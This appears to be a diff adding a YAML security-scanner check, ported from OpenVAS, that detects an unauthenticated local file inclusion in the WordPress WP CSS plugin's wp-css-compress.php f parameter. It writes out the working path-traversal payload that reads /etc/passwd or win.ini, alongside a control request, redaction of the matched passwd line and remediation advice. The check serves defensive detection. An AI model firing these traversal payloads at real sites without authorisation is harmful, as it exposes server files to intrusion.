@@ -1,0 +1,218 @@
+# WordPress WP CSS wp-css-compress.php f parameter local file inclusion (no CVE)
+#
+# the WordPress WP CSS plugin includes the file named by the f parameter of wp-content/plugins/wp-css/wp-css-compress.php with no check on the value; a ../ sequence includes any file the web server user can read.
+#
+# Detection (benign, read-only), for each usual folder (web root, /wordpress, /blog):
+#   GET <dir>/wp-content/plugins/wp-css/wp-css-compress.php?f=<15 x ..%2f>etc/passwd (windows/win.ini when no passwd
+#   line comes back). The content of the file in the reply confirms the
+#   inclusion. QoD 75.
+#
+# Improvements over the reference check (2011/gb_wordpress_wp_css_lfi_vuln.nasl):
+#   - Fifteen "..%2f" levels; windows/win.ini is tried too.
+#   - A control request (same vector, a path in an absent random directory that
+#     still ends with the file that hit) must come back WITHOUT any of these
+#     files and with the same HTTP status; a blanket responder is not reported
+#     (fail-closed).
+#   - The account name (unless "root"), password field and gecos of the uid-0
+#     line are redacted before they reach the finding.
+#
+# Ported from OpenVAS/Greenbone NVT 2011/gb_wordpress_wp_css_lfi_vuln.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.902723, GPL-2.0-only).
+uid: 00928a3b-a5a9-4f03-8ab3-0f1bc5e9a9d5
+name: "WordPress WP CSS wp-css-compress.php f parameter local file inclusion"
+description: |
+  Tests the WordPress WP CSS plugin for the unauthenticated local file inclusion in the f
+  parameter of wp-content/plugins/wp-css/wp-css-compress.php. Under the usual folders (the web root, /wordpress, /blog) the feed requests
+  the script with f set to a ../ sequence ending in etc/passwd; when no passwd content comes back,
+  windows/win.ini is tried the same way. The content of the file in the reply
+  confirms the inclusion. A control request for an absent random file through
+  the same vector must not return any of these files, so a server that serves
+  the same content on every request is not reported. Only world-readable
+  system files are read. The account name (unless root), password field and
+  gecos of the uid-0 line are redacted from the evidence.
+cves: []
+severity: medium
+category: file-read
+confidence_base: 0.30
+tags: [wordpress-wp-css, php, lfi, local-file-inclusion, path-traversal, file-read, unauthenticated]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://wordpress.org/plugins/wp-css/"
+  # OpenVAS/Greenbone NASL 2011/gb_wordpress_wp_css_lfi_vuln.nasl (GPL-2.0-only)
+
+steps:
+  # ── Loop group: every following step runs once per (folder, vector) pair.
+  # Each pass resets the values it reads, so nothing is left over.
+  - id: init-passwd-r
+    action: set_var
+    var_name: passwd_r
+    var_value: {status: 0, body: ""}
+    loop:
+      var: t
+      over:
+        - {d: ""}
+        - {d: "/wordpress"}
+        - {d: "/blog"}
+
+  - id: init-lin-proof
+    action: set_var
+    var_name: lin_proof
+    var_value: ""
+
+  - id: init-win-file
+    action: set_var
+    var_name: win_file
+    var_value: ""
+
+  - id: init-winini-r
+    action: set_var
+    var_name: winini_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-r
+    action: set_var
+    var_name: ctrl_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  # Requests for one file through the vector of this pass.
+  - id: build-requests
+    action: script
+    code: |
+      let up = "..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f..%2f";
+      let absent = up + "noctis-absent-" + oob_token + "/";
+      let p = t.d + "/wp-content/plugins/wp-css/wp-css-compress.php?f=";
+      let r = #{};
+      r.base = t.d + "/wp-content/plugins/wp-css/wp-css-compress.php";
+      r.passwd = #{path: p + up + "etc/passwd"};
+      r.winini = #{path: p + up + "windows/win.ini"};
+      r.ctrl_passwd = #{path: p + absent + "etc/passwd"};
+      r.ctrl_winini = #{path: p + absent + "windows/win.ini"};
+      r.label = t.d + "/wp-content/plugins/wp-css/wp-css-compress.php with the f parameter";
+      r
+    store_as: rq
+
+  # ── Linux: /etc/passwd ───────────────────────────────────────────────────
+  - id: read-passwd
+    action: http_request
+    method: GET
+    path: "{{rq.passwd.path}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    store_as: passwd_r
+
+  # No on_match: the raw body must not become evidence.
+  # name:pw:0:gid:gecos:home:shell — only the name, gid and home:shell are captured.
+  - id: passwd-content
+    action: match
+    source: passwd_r.body
+    pattern: "(?m)(?:^|>)([^:\\r\\n<>]+):[^:\\r\\n]*:0:([0-9]+):[^:\\r\\n]*:([^:\\r\\n]*:[^:\\r\\n<]*)"
+    store_as: passwd_m
+
+  - id: passwd-redact
+    action: script
+    code: |
+      if passwd_m.matched && passwd_m.captures.len() > 2 {
+        let name = passwd_m.captures[0];
+        name.trim();
+        if name == "root" {
+          "root:<redacted>:0:" + passwd_m.captures[1] + ":<redacted>:" + passwd_m.captures[2]
+        } else {
+          "<redacted>:<redacted>:0:" + passwd_m.captures[1] + ":<redacted>:<redacted>"
+        }
+      } else { "" }
+    store_as: lin_proof
+
+  # ── Windows: windows/win.ini — only when the page answered (200) and the
+  # Linux read gave nothing ────────────────────────────────────────────────
+  - id: read-winini
+    action: http_request
+    method: GET
+    path: "{{rq.winini.path}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'lin_proof == "" && passwd_r.status == 200'
+    store_as: winini_r
+
+  - id: winini-content
+    action: match
+    source: winini_r.body
+    pattern: "(?i)(; for 16-bit app support|\\[fonts\\])"
+    condition: 'lin_proof == "" && passwd_r.status == 200'
+    on_match:
+      set_vars:
+        win_file: "windows/win.ini"
+
+  # ── Control: same vector, absent random directory, same file name at the
+  # end (a honeypot keying a fake file on the path suffix answers it too) ──
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{rq.ctrl_passwd.path}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'lin_proof != ""'
+    store_as: ctrl_r
+
+  - id: control-winini
+    action: http_request
+    method: GET
+    path: "{{rq.ctrl_winini.path}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'lin_proof == "" && win_file != ""'
+    store_as: ctrl_r
+
+  - id: control-content
+    action: match
+    source: ctrl_r.body
+    pattern: "(?mi)((?:^|>)[^:\\r\\n<>]+:[^:\\r\\n]*:0:[0-9]+:|; for 16-bit app support|\\[fonts\\])"
+    condition: 'lin_proof != "" || win_file != ""'
+    on_match:
+      set_vars:
+        ctrl_hit: true
+
+  # ── Findings (control answered with the same status and stayed clean) ────
+  - id: report-passwd
+    action: match
+    source: lin_proof
+    pattern: "^(?:root|<redacted>):<redacted>:0:[0-9]+:"
+    condition: "ctrl_r.status != 0 && ctrl_r.status == passwd_r.status && ctrl_hit == false"
+    on_match:
+      finding:
+        title: "WordPress WP CSS wp-css-compress.php f parameter local file inclusion"
+        description: "An unauthenticated request to the WordPress WP CSS plugin with the f parameter made of a ../ sequence ending in etc/passwd returned the content of /etc/passwd, while the same request for an absent file did not. The same flaw includes any other file the web server user can read."
+        remediation: "Update or remove the WordPress WP CSS plugin: make the f parameter accept only a fixed list of names, never pass request input to file functions."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "{{rq.label}} set to 15 x ..%2f followed by etc/passwd returned /etc/passwd; control for an absent file returned no file content ({{lin_proof}})"
+      stop: true
+
+  - id: report-winini
+    action: match
+    source: win_file
+    pattern: "^windows/win\\.ini$"
+    condition: 'win_file != "" && ctrl_r.status != 0 && ctrl_r.status == winini_r.status && ctrl_hit == false'
+    on_match:
+      finding:
+        title: "WordPress WP CSS wp-css-compress.php f parameter local file inclusion"
+        description: "An unauthenticated request to the WordPress WP CSS plugin with the f parameter made of a ../ sequence ending in windows/win.ini returned the content of win.ini, while the same request for an absent file did not. The same flaw includes any other file the web server user can read."
+        remediation: "Update or remove the WordPress WP CSS plugin: make the f parameter accept only a fixed list of names, never pass request input to file functions."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "{{rq.label}} set to 15 x ..%2f followed by windows/win.ini returned the content of win.ini; control for an absent file returned no file content"
+      stop: true
